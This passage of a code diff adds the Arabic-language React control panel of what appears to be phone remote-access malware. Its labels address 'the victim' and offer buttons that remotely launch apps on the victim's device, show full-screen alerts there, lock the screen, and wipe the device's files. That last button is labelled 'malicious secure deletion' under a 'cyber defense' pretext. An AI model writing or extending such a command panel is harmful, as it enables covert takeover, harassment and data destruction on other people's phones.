+                        {/* Tab 5: Advanced Controls & Security features */}
+                        {activeTab === 'control' && (
+                            <div className="bg-cyber-card border border-cyber-border rounded-3xl p-6 glow-border">
+                                <h3 className="text-xl font-black text-[#ffffff] border-b border-cyber-border pb-4 mb-8 flex items-center gap-2">
+                                    <ion-icon name="settings-outline"></ion-icon>
+                                    <span>⚙️ واجهة العمليات والتحكم اللاسلكي الأمن</span>
+                                </h3>
+
+                                <div className="grid grid-cols-1 md:grid-cols-2 gap-8">
+                                    {/* Command Form Panel A */}
+                                    <div className="bg-black/40 border border-cyber-border p-6 rounded-2xl flex flex-col justify-between">
+                                        <div>
+                                            <h4 className="text-md font-bold text-white mb-2 flex items-center gap-2">
+                                                <ion-icon name="open-outline" class="text-cyber-green"></ion-icon>
+                                                <span>📱 تشغيل تطبيق مخصص عن بعد</span>
+                                            </h4>
+                                            <p className="text-xs text-zinc-500 mb-6 font-mono">سيعمل التطبيق في واجهة هاتف الضحية تلقائياً</p>
+                                            
+                                            <input 
+                                                type="text" 
+                                                value={packageName}
+                                                onChange={(e) => setPackageName(e.target.value)}
+                                                placeholder="مثال: com.whatsapp أو com.facebook.katana"
+                                                className="w-full bg-zinc-950 border border-cyber-border focus:border-cyber-green outline-none py-3 px-4 rounded-xl text-center text-xs text-cyber-green font-mono mb-6"
+                                            />
+                                        </div>
+
+                                        <button 
+                                            onClick={() => {
+                                                if(!packageName.trim()) { alert("يرجى كتابة اسم حزمة البرنامج."); return; }
+                                                sendCommand("LAUNCH_PACKAGE", packageName.trim());
+                                                setPackageName("");
+                                            }}
+                                            className="w-full bg-cyber-green text-black font-black py-3 rounded-xl text-xs transition-all"
+                                        >
+                                            🚀 إطلاق وتشغيل الحزمة
+                                        </button>
+                                    </div>
+
+                                    {/* Command Form Panel B */}
+                                    <div className="bg-black/40 border border-cyber-border p-6 rounded-2xl flex flex-col justify-between">
+                                        <div>
+                                            <h4 className="text-md font-bold text-white mb-2 flex items-center gap-2">
+                                                <ion-icon name="chatbox-ellipses-outline" class="text-cyber-green"></ion-icon>
+                                                <span>🔔 إرسال رسالة تنبيه طارئة للضحية</span>
+                                            </h4>
+                                            <p className="text-xs text-zinc-500 mb-6 font-mono">ستظهر كرسالة بملء الشاشة على واجهة الضحية فوراً</p>
+                                            
+                                            <input 
+                                                type="text" 
+                                                value={alertText}
+                                                onChange={(e) => setAlertText(e.target.value)}
+                                                placeholder="أدخل رسالة التنبيه الطارئة..."
+                                                className="w-full bg-zinc-950 border border-cyber-border focus:border-cyber-green outline-none py-3 px-4 rounded-xl text-right text-xs text-cyber-green font-bold mb-6"
+                                            />
+                                        </div>
+
+                                        <button 
+                                            onClick={() => {
+                                                if(!alertText.trim()) { alert("الرجاء كتابة رسالة التنبيه."); return; }
+                                                sendCommand("SHOW_ALERT", alertText.trim());
+                                                setAlertText("");
+                                            }}
+                                            className="w-full bg-cyber-green text-black font-black py-3 rounded-xl text-xs transition-all"
+                                        >
+                                            📣 إرسال وعرض التنبيه
+                                        </button>
+                                    </div>
+
+                                    {/* Fast Actions Grid */}
+                                    <div className="md:col-span-2 bg-black/20 border border-cyber-border p-6 rounded-2xl relative overflow-hidden">
+                                        <h4 className="text-md font-bold text-white border-b border-cyber-border/40 pb-3 mb-6">
+                                            🚨 تحكمات أمنية حرجة لحالات الطوارئ
+                                        </h4>
+                                        
+                                        <div className="grid grid-cols-1 sm:grid-cols-2 gap-4">
+                                            <div className="border border-red-500/20 bg-red-950/5 p-4 rounded-xl flex items-center justify-between">
+                                                <div className="text-right">
+                                                    <h5 className="text-xs font-bold text-[#fefefe] mb-1">🔐 قفل شاشة الهاتف</h5>
+                                                    <p className="text-[10px] text-zinc-500">يقوم بقفل شاشة الهاتف وعرض شاشة الأمان</p>
+                                                </div>
+                                                <button 
+                                                    onClick={() => sendCommand("LOCK_DEVICE")}
+                                                    className="bg-red-500/10 border border-red-500 text-red-500 hover:bg-red-500 hover:text-white rounded-lg px-4 py-2 text-[10px] font-bold transition-all"
+                                                >
+                                                    تشغيل قفل الأمان
+                                                </button>
+                                            </div>
+
+                                            <div className="border border-red-500/20 bg-red-950/5 p-4 rounded-xl flex items-center justify-between">
+                                                <div className="text-right">
+                                                    <h5 className="text-xs font-bold text-[#fefefe] mb-1">🧹 حذف خبيث آمن للملفات</h5>
+                                                    <p className="text-[10px] text-zinc-500">مسح آمن وشامل لرفع مستوى الدفاع السيبراني</p>
+                                                </div>
+                                                <button 
+                                                    onClick={() => {
+                                                        const conf = confirm("⚠️ تنبيه: هل تريد حقاً مسح ملفات الجهاز؟ لا يمكن التراجع عن هذا الإجراء.");
+                                                        if(conf) sendCommand("WIPE_DATA");
+                                                    }}
+                                                    className="bg-red-500/10 border border-red-500 text-red-500 hover:bg-red-500 hover:text-white rounded-lg px-4 py-2 text-[10px] font-bold transition-all"
+                                                >
+                                                    بدء المسح الآمن
+                                                </button>
+                                            </div>
+                                        </div>
+                                    </div>
+                                </div>
+                            </div>
+                        )}
+                    </main>
+                </div>
+            );
+        }
+
+        const container = document.getElementById('react-root');
+        const root = ReactDOM.createRoot(container);
+        root.render(<App />);
+    </script>
+</body>
+</html>
